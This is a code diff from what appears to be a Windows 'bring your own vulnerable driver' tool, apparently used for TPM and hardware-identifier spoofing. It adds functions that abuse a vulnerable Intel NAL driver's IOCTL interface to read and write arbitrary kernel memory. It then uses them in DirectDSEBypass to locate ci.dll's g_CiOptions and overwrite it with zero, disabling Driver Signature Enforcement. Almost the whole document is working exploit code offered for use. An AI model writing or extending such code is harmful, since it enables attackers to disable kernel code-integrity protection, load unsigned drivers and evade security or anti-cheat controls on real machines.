@@ -707,9 +707,7 @@ static HANDLE g_hDev = INVALID_HANDLE_VALUE;
 typedef struct { ULONG_PTR PhysAddr; ULONG Size; } RTKIO_MAP_IN;
 typedef struct { ULONG_PTR PhysAddr; ULONG_PTR MappedVA; ULONG Size; } RTKIO_MAP_OUT;
 typedef struct { ULONG_PTR PhysAddr; ULONG_PTR MappedVA; ULONG Size; } RTKIO_UNMAP_IN;
-typedef struct { ULONG_PTR Off; ULONG Size; ULONG Pad; } NAL_MAP_IN;
-typedef struct { ULONG_PTR Off; ULONG_PTR Kern; ULONG_PTR User; ULONG Size; } NAL_MAP_OUT;
-typedef struct { ULONG_PTR Off; ULONG_PTR Kern; ULONG_PTR User; ULONG Size; } NAL_UNMAP_IN;
+/* NAL uses command-based protocol via IOCTL 0x80862007 — see NalKernelRead4/Write4 */
 typedef struct { ULONG_PTR PhysAddr; ULONG Size; } AMI_MAP_IN;
 typedef struct { ULONG_PTR MappedVA; } AMI_MAP_OUT;
 #pragma pack(pop)
@@ -760,6 +758,52 @@ static LPCWSTR g_NalDevNames[] = {
 };
 
 static DWORD g_AmiWorkingIoctl = 0;
+static BOOL  g_NalKvaSupport = FALSE;
+
+/* NAL command-based protocol: read/write kernel VA directly (no MmMapIoSpace, no PFN corruption) */
+#define NAL_CMD_READ_DWORD  0x0F
+#define NAL_CMD_WRITE_DWORD 0x15
+#define NAL_CMD_MAP         0x19
+
+static BOOL NalKernelRead4(ULONG_PTR kernelVA, PULONG pValue)
+{
+    if (g_hDev == INVALID_HANDLE_VALUE || g_VulnType != VULN_NAL) return FALSE;
+    BYTE buf[0x20] = {0};
+    *(ULONG_PTR*)(buf + 0x00) = NAL_CMD_READ_DWORD;
+    *(ULONG*)(buf + 0x08)     = 0x10;
+    *(ULONG_PTR*)(buf + 0x18) = kernelVA;
+    DWORD ret = 0;
+    if (!DeviceIoControl(g_hDev, IOCTL_NAL_MAP, buf, 0x20, buf, 0x20, &ret, NULL))
+        return FALSE;
+    if (pValue) *pValue = *(ULONG*)(buf + 0x10);
+    return TRUE;
+}
+
+static BOOL NalKernelWrite4(ULONG_PTR kernelVA, ULONG value)
+{
+    if (g_hDev == INVALID_HANDLE_VALUE || g_VulnType != VULN_NAL) return FALSE;
+    BYTE buf[0x28] = {0};
+    *(ULONG_PTR*)(buf + 0x00) = NAL_CMD_WRITE_DWORD;
+    *(ULONG*)(buf + 0x08)     = 0x18;
+    *(ULONG_PTR*)(buf + 0x18) = kernelVA;
+    *(ULONG*)(buf + 0x20)     = value;
+    DWORD ret = 0;
+    if (!DeviceIoControl(g_hDev, IOCTL_NAL_MAP, buf, 0x28, buf, 0x28, &ret, NULL))
+        return FALSE;
+    return TRUE;
+}
+
+static BOOL NalTestKva(void)
+{
+    /* Test by reading KUSER_SHARED_DATA.NtMajorVersion (always 10 on Win10/11) */
+    ULONG ver = 0;
+    if (NalKernelRead4(0xFFFFF7800000026C, &ver) && ver == 10) {
+        g_NalKvaSupport = TRUE;
+        LogOk(L"NAL kernel VA read OK (NtMajorVersion=%u)", ver);
+        return TRUE;
+    }
+    return FALSE;
+}
 
 static BOOL SvcLoad(LPCWSTR path, LPCWSTR name)
 {
@@ -1276,44 +1320,42 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
         return FALSE;
     }
     else if (g_VulnType == VULN_NAL) {
-        DWORD nalIoctls[] = { IOCTL_NAL_MAP, IOCTL_NAL_MAP2 };
-        BOOL ioc = FALSE; DWORD e1 = 0;
-        NAL_MAP_OUT out = {0};
-
-        for (int ni = 0; ni < 2 && !ioc; ni++) {
-            /* Try packed structs (16 in, 28 out) */
-            NAL_MAP_IN in = { alignPA, mapSz, 0 };
-            memset(&out, 0, sizeof(out));
-            ioc = DeviceIoControl(g_hDev, nalIoctls[ni], &in,sizeof(in), &out,sizeof(out), &ret, NULL);
-            e1 = GetLastError();
-            if (g_PhysDbg) LogInfo(L"NAL packed[%d] ioctl=%08X: %s err=%lu in=%u out=%u User=%llX",
-                ni, nalIoctls[ni], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in), (UINT)sizeof(out), (ULONG64)out.User);
-            if (ioc) break;
-            /* Try with 32-byte output (naturally aligned) */
-            BYTE outBig[32] = {0};
-            ioc = DeviceIoControl(g_hDev, nalIoctls[ni], &in,sizeof(in), outBig,32, &ret, NULL);
-            e1 = GetLastError();
-            if (g_PhysDbg) LogInfo(L"NAL big[%d] ioctl=%08X: %s err=%lu in=%u out=32 ret=%lu",
-                ni, nalIoctls[ni], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in), ret);
-            if (ioc) {
-                out.Off = *(ULONG_PTR*)(outBig);
-                out.Kern = *(ULONG_PTR*)(outBig+8);
-                out.User = *(ULONG_PTR*)(outBig+16);
-                out.Size = *(ULONG*)(outBig+24);
-                break;
-            }
+        /* NAL command-based protocol: MAP(0x19) → kernel VA, then read via cmd 0x0F */
+        BYTE mapBuf[0x38] = {0};
+        *(ULONG_PTR*)(mapBuf + 0x00) = NAL_CMD_MAP;
+        *(ULONG*)(mapBuf + 0x08)     = 0x28;
+        *(ULONG_PTR*)(mapBuf + 0x20) = alignPA;
+        *(ULONG*)(mapBuf + 0x28)     = mapSz;
+        BOOL ioc = DeviceIoControl(g_hDev, IOCTL_NAL_MAP, mapBuf, 0x38, mapBuf, 0x38, &ret, NULL);
+        DWORD e1 = GetLastError();
+        ULONG_PTR mappedKVA = *(ULONG_PTR*)(mapBuf + 0x18);
+        if (g_PhysDbg) LogInfo(L"NAL MAP cmd: %s err=%lu PA=%llX KVA=%llX",
+            ioc?L"OK":L"FAIL", e1, (ULONG64)alignPA, (ULONG64)mappedKVA);
+        if (!ioc || !mappedKVA) {
+            if(g_PhysDbg) LogFail(L"NAL MAP failed for PA=%llX", (ULONG64)alignPA);
+            return FALSE;
         }
-        if (!ioc) { if(g_PhysDbg) ProbeDriverIoctls(); return FALSE; }
-        if (!out.User) { if(g_PhysDbg) LogFail(L"NAL MAP returned User=0"); return FALSE; }
-        __try { RtlCopyMemory(buf, (PVOID)(out.User+off), sz); }
-        __except(EXCEPTION_EXECUTE_HANDLER) { NAL_UNMAP_IN u={alignPA,out.Kern,out.User,mapSz};
-            DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
-            DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP2,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
-        NAL_UNMAP_IN u={alignPA,out.Kern,out.User,mapSz};
-        DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
-        DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP2,&u,sizeof(u),NULL,0,&ret,NULL);
-        if(g_PhysDbg) { LogOk(L"NAL read OK from PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
-        return TRUE;
+        BOOL readOk = TRUE;
+        ULONG_PTR readAddr = mappedKVA + off;
+        BYTE *dst = (BYTE*)buf;
+        for (ULONG done = 0; done < sz && readOk; ) {
+            ULONG chunk = ((sz - done) >= 4) ? 4 : (sz - done);
+            ULONG val = 0;
+            if (NalKernelRead4(readAddr + done, &val)) {
+                RtlCopyMemory(dst + done, &val, chunk);
+                done += chunk;
+            } else { readOk = FALSE; }
+        }
+        /* UNMAP via IOCTL 0x8086200B */
+        BYTE unmapBuf[0x38] = {0};
+        *(ULONG_PTR*)(unmapBuf + 0x00) = NAL_CMD_MAP;
+        *(ULONG*)(unmapBuf + 0x08)     = 0x28;
+        *(ULONG_PTR*)(unmapBuf + 0x18) = mappedKVA;
+        *(ULONG_PTR*)(unmapBuf + 0x20) = alignPA;
+        *(ULONG*)(unmapBuf + 0x28)     = mapSz;
+        DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
+        if(g_PhysDbg && readOk) { LogOk(L"NAL read OK from PA=%llX via MAP+KVA", (ULONG64)pa); g_PhysDbg=FALSE; }
+        return readOk;
     }
     else if (g_VulnType == VULN_AMI) {
         AMI_MAP_IN in = { alignPA, mapSz };
@@ -1466,15 +1508,32 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
         return TRUE;
     }
     else if (g_VulnType == VULN_NAL) {
-        NAL_MAP_IN in = { alignPA, mapSz, 0 };
-        NAL_MAP_OUT out = {0};
-        if (!DeviceIoControl(g_hDev, IOCTL_NAL_MAP, &in,sizeof(in), &out,sizeof(out), &ret, NULL)) return FALSE;
-        __try { RtlCopyMemory((PVOID)(out.User+off), buf, sz); }
-        __except(EXCEPTION_EXECUTE_HANDLER) { NAL_UNMAP_IN u={alignPA,out.Kern,out.User,mapSz};
-            DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
-        NAL_UNMAP_IN u={alignPA,out.Kern,out.User,mapSz};
-        DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
-        return TRUE;
+        BYTE mapBuf[0x38] = {0};
+        *(ULONG_PTR*)(mapBuf + 0x00) = NAL_CMD_MAP;
+        *(ULONG*)(mapBuf + 0x08)     = 0x28;
+        *(ULONG_PTR*)(mapBuf + 0x20) = alignPA;
+        *(ULONG*)(mapBuf + 0x28)     = mapSz;
+        if (!DeviceIoControl(g_hDev, IOCTL_NAL_MAP, mapBuf, 0x38, mapBuf, 0x38, &ret, NULL)) return FALSE;
+        ULONG_PTR mappedKVA = *(ULONG_PTR*)(mapBuf + 0x18);
+        if (!mappedKVA) return FALSE;
+        BOOL writeOk = TRUE;
+        ULONG_PTR writeAddr = mappedKVA + off;
+        BYTE *src = (BYTE*)buf;
+        for (ULONG done = 0; done < sz && writeOk; ) {
+            ULONG chunk = ((sz - done) >= 4) ? 4 : (sz - done);
+            ULONG val = 0;
+            RtlCopyMemory(&val, src + done, chunk);
+            if (!NalKernelWrite4(writeAddr + done, val)) writeOk = FALSE;
+            done += chunk;
+        }
+        BYTE unmapBuf[0x38] = {0};
+        *(ULONG_PTR*)(unmapBuf + 0x00) = NAL_CMD_MAP;
+        *(ULONG*)(unmapBuf + 0x08)     = 0x28;
+        *(ULONG_PTR*)(unmapBuf + 0x18) = mappedKVA;
+        *(ULONG_PTR*)(unmapBuf + 0x20) = alignPA;
+        *(ULONG*)(unmapBuf + 0x28)     = mapSz;
+        DeviceIoControl(g_hDev, IOCTL_NAL_UNMAP, unmapBuf, 0x38, unmapBuf, 0x38, &ret, NULL);
+        return writeOk;
     }
     else if (g_VulnType == VULN_AMI) {
         AMI_MAP_IN in = { alignPA, mapSz };
@@ -1795,9 +1854,40 @@ static BOOL DirectDSEBypass(void)
     LogInfo(L"DirectDSE: %d candidate g_CiOptions RVAs from CiInitialize", nCand);
     if (!nCand) { LogFail(L"DirectDSE: no candidate RVAs"); return FALSE; }
 
-    /* Step 2: find DTB (CR3) via page-table scanning
-       NAL/AMI: safe MAP+UNMAP, can scan freely
-       RTKIO: limited to common DTBs only (PFN risk) */
+    /* NAL kernel VA path: read/write ci.dll directly — no DTB, no MmMapIoSpace, no PFN risk */
+    if (g_NalKvaSupport) {
+        LogInfo(L"DirectDSE: using NAL kernel VA path (zero PFN risk)");
+        ULONG_PTR ciOptionsRVA = 0;
+        for (int i = 0; i < nCand; i++) {
+            ULONG_PTR va = g_CiBase + candidateRVAs[i];
+            ULONG val = 0;
+            if (!NalKernelRead4(va, &val)) {
+                LogInfo(L"DirectDSE: NalKernelRead4(%llX) failed for RVA %llX", (ULONG64)va, (ULONG64)candidateRVAs[i]);
+                continue;
+            }
+            LogInfo(L"DirectDSE: candidate RVA=%llX VA=%llX val=0x%X", (ULONG64)candidateRVAs[i], (ULONG64)va, val);
+            if (val==0x6||val==0x26||val==0x0E||val==0x1E||val==0x8||val==0x28) {
+                ciOptionsRVA = candidateRVAs[i];
+                g_CiOptionsOrig = val;
+                g_CiOptionsVA = va;
+                LogOk(L"DirectDSE: g_CiOptions RVA=0x%llX VA=%llX val=0x%X",
+                    (ULONG64)ciOptionsRVA, (ULONG64)va, val);
+                break;
+            }
+        }
+        if (!ciOptionsRVA) { LogFail(L"DirectDSE: g_CiOptions not found among %d candidates (NAL KVA)", nCand); return FALSE; }
+
+        if (!NalKernelWrite4(g_CiOptionsVA, 0)) { LogFail(L"DirectDSE: NalKernelWrite4 failed"); return FALSE; }
+        ULONG check = 0xFFFF;
+        NalKernelRead4(g_CiOptionsVA, &check);
+        if (check != 0) { LogFail(L"DirectDSE: verify failed (read back 0x%X)", check); return FALSE; }
+
+        g_DsePatched = TRUE;
+        LogOk(L"DirectDSE: g_CiOptions patched to 0 (was 0x%X) via NAL kernel VA", g_CiOptionsOrig);
+        return TRUE;
+    }
+
+    /* Fallback: DTB + page-table walk (for RTKIO/AMI) */
     BOOL safeDriver = (g_VulnType == VULN_NAL || g_VulnType == VULN_AMI);
     LogInfo(L"DirectDSE: finding DTB (driver=%s, safe=%d)...",
         safeDriver ? L"NAL/AMI" : L"RTKIO", safeDriver);
@@ -1809,8 +1899,7 @@ static BOOL DirectDSEBypass(void)
     }
     LogOk(L"DirectDSE: DTB=%llX", (ULONG64)g_DTB);
 
-    /* Step 3: translate ci.dll g_CiOptions VA → PA via page tables */
-    ULONG_PTR ciOptionsRVA = 0;
+    ULONG_PTR ciOptionsRVA2 = 0;
     for (int i = 0; i < nCand; i++) {
         ULONG_PTR va = g_CiBase + candidateRVAs[i];
         ULONG_PTR pa = V2P(va);
@@ -1818,23 +1907,22 @@ static BOOL DirectDSEBypass(void)
         ULONG val = 0;
         if (!PhysRead(pa, &val, 4)) continue;
         if (val==0x6||val==0x26||val==0x0E||val==0x1E||val==0x8||val==0x28) {
-            ciOptionsRVA = candidateRVAs[i];
+            ciOptionsRVA2 = candidateRVAs[i];
             g_CiOptionsOrig = val;
             g_CiOptionsPA = pa;
             g_CiOptionsVA = va;
             LogOk(L"DirectDSE: g_CiOptions RVA=0x%llX VA=%llX PA=%llX val=0x%X",
-                (ULONG64)ciOptionsRVA, (ULONG64)va, (ULONG64)pa, val);
+                (ULONG64)ciOptionsRVA2, (ULONG64)va, (ULONG64)pa, val);
             break;
         }
     }
-    if (!ciOptionsRVA) { LogFail(L"DirectDSE: g_CiOptions value not found among %d candidates", nCand); return FALSE; }
+    if (!ciOptionsRVA2) { LogFail(L"DirectDSE: g_CiOptions value not found among %d candidates", nCand); return FALSE; }
 
-    /* Step 4: patch g_CiOptions to 0 */
     ULONG zero = 0;
     if (!PhysWrite(g_CiOptionsPA, &zero, 4)) { LogFail(L"DirectDSE: PhysWrite failed"); return FALSE; }
-    ULONG check = 0xFFFF;
-    PhysRead(g_CiOptionsPA, &check, 4);
-    if (check != 0) { LogFail(L"DirectDSE: verify failed (read back 0x%X)", check); return FALSE; }
+    ULONG check2 = 0xFFFF;
+    PhysRead(g_CiOptionsPA, &check2, 4);
+    if (check2 != 0) { LogFail(L"DirectDSE: verify failed (read back 0x%X)", check2); return FALSE; }
 
     g_DsePatched = TRUE;
     LogOk(L"DirectDSE: g_CiOptions patched to 0 (was 0x%X) via DTB page-walk", g_CiOptionsOrig);
@@ -1843,8 +1931,12 @@ static BOOL DirectDSEBypass(void)
 
 static void DirectDSERestore(void)
 {
-    if (!g_DsePatched || !g_CiOptionsPA) return;
-    PhysWrite(g_CiOptionsPA, &g_CiOptionsOrig, 4);
+    if (!g_DsePatched) return;
+    if (g_NalKvaSupport && g_CiOptionsVA) {
+        NalKernelWrite4(g_CiOptionsVA, g_CiOptionsOrig);
+    } else if (g_CiOptionsPA) {
+        PhysWrite(g_CiOptionsPA, &g_CiOptionsOrig, 4);
+    } else return;
     g_DsePatched = FALSE;
     LogInfo(L"DirectDSE: restored g_CiOptions to 0x%X", g_CiOptionsOrig);
 }
@@ -1997,6 +2089,7 @@ static void UnloadVulnDriver(void)
     default: break;
     }
     g_VulnType=VULN_NONE;
+    g_NalKvaSupport=FALSE;
 }
 
 /* ================================================================
@@ -2445,10 +2538,23 @@ static DWORD ThreadBootDriverInstallInner(void)
 
     LogOk(L"Drivers extracted");
 
-    /* Phase 1: BYOVD — try NAL → AMI → RTKIO (NAL/AMI safe MAP+UNMAP for DSE scan) */
+    /* Phase 1: BYOVD — try NAL (kernel VA) → AMI → RTKIO */
     LogInfo(L"Loading BYOVD...");
     BOOL vulnOk = TryLoadVulnDriver(tmpDir, L"sawaf64e.sys",
         NAL_SERVICE_NAME, NAL_DEVICE_NAME, VULN_NAL);
+    if (vulnOk) {
+        if (NalTestKva()) {
+            LogOk(L"NAL kernel VA access confirmed — zero PFN risk path");
+        } else {
+            LogInfo(L"NAL KVA test failed, trying PhysRead...");
+            g_PhysDbg = TRUE;
+            UCHAR tb[8] = {0};
+            if (!PhysRead(0x1000, tb, 8) || !(tb[0]|tb[1]|tb[2]|tb[3])) {
+                LogInfo(L"NAL PhysRead also failed, unloading...");
+                UnloadVulnDriver(); vulnOk = FALSE;
+            }
+        }
+    }
     if (!vulnOk) {
         LogInfo(L"NAL failed, trying AMI...");
         vulnOk = TryLoadVulnDriver(tmpDir, L"SawafV1X64_1.sys",
@@ -2460,7 +2566,9 @@ static DWORD ThreadBootDriverInstallInner(void)
             RTKIO_SERVICE_NAME, RTKIO_DEVICE_NAME, VULN_RTKIO);
     }
     if (!vulnOk) { LogFail(L"BYOVD failed (all 3 drivers)"); goto cleanup_files; }
-    LogOk(L"BYOVD loaded");
+    LogOk(L"BYOVD loaded (%s%s)",
+        g_VulnType==VULN_NAL?L"NAL":g_VulnType==VULN_AMI?L"AMI":L"RTKIO",
+        g_NalKvaSupport?L" +KVA":L"");
 
     /* Phase 2: DSE bypass via DTB + page-table walk */
     FindModuleBases();
@@ -2604,16 +2712,21 @@ static DWORD WINAPI ThreadTpmSpoof(LPVOID lpParam)
                     LogInfo(L"[6/6] %s: load failed (err=%lu)", byovd[bi].name, GetLastError());
                     continue;
                 }
-                LogOk(L"[6/6] %s loaded, testing PhysRead...", byovd[bi].name);
-                g_PhysDbg = TRUE;
-                UCHAR testBuf[8] = {0};
-                if (PhysRead(0x1000, testBuf, 8) && (testBuf[0]|testBuf[1]|testBuf[2]|testBuf[3])) {
-                    LogOk(L"[6/6] %s PhysRead OK (%02X %02X %02X %02X)",
-                        byovd[bi].name, testBuf[0], testBuf[1], testBuf[2], testBuf[3]);
+                LogOk(L"[6/6] %s loaded, testing...", byovd[bi].name);
+                if (byovd[bi].type == VULN_NAL && NalTestKva()) {
+                    LogOk(L"[6/6] NAL kernel VA access OK");
                     memOk = TRUE;
                 } else {
-                    LogInfo(L"[6/6] %s PhysRead failed, unloading...", byovd[bi].name);
-                    UnloadVulnDriver();
+                    g_PhysDbg = TRUE;
+                    UCHAR testBuf[8] = {0};
+                    if (PhysRead(0x1000, testBuf, 8) && (testBuf[0]|testBuf[1]|testBuf[2]|testBuf[3])) {
+                        LogOk(L"[6/6] %s PhysRead OK (%02X %02X %02X %02X)",
+                            byovd[bi].name, testBuf[0], testBuf[1], testBuf[2], testBuf[3]);
+                        memOk = TRUE;
+                    } else {
+                        LogInfo(L"[6/6] %s test failed, unloading...", byovd[bi].name);
+                        UnloadVulnDriver();
+                    }
                 }
             }
             if (memOk) {
@@ -2719,16 +2832,21 @@ static DWORD WINAPI ThreadPermanentSpoof(LPVOID lpParam)
                     LogInfo(L"[3/9] %s: load failed (err=%lu)", bd[bi].name, GetLastError());
                     continue;
                 }
-                LogOk(L"[3/9] %s loaded, testing PhysRead...", bd[bi].name);
-                g_PhysDbg = TRUE;
-                UCHAR tb[8]={0};
-                if (PhysRead(0x1000, tb, 8) && (tb[0]|tb[1]|tb[2]|tb[3])) {
-                    LogOk(L"[3/9] %s PhysRead OK (%02X %02X %02X %02X)",
-                        bd[bi].name, tb[0],tb[1],tb[2],tb[3]);
+                LogOk(L"[3/9] %s loaded, testing...", bd[bi].name);
+                if (bd[bi].type == VULN_NAL && NalTestKva()) {
+                    LogOk(L"[3/9] NAL kernel VA access OK");
                     memOk2 = TRUE;
                 } else {
-                    LogInfo(L"[3/9] %s PhysRead failed, unloading...", bd[bi].name);
-                    UnloadVulnDriver();
+                    g_PhysDbg = TRUE;
+                    UCHAR tb[8]={0};
+                    if (PhysRead(0x1000, tb, 8) && (tb[0]|tb[1]|tb[2]|tb[3])) {
+                        LogOk(L"[3/9] %s PhysRead OK (%02X %02X %02X %02X)",
+                            bd[bi].name, tb[0],tb[1],tb[2],tb[3]);
+                        memOk2 = TRUE;
+                    } else {
+                        LogInfo(L"[3/9] %s test failed, unloading...", bd[bi].name);
+                        UnloadVulnDriver();
+                    }
                 }
             }
             if (memOk2) {
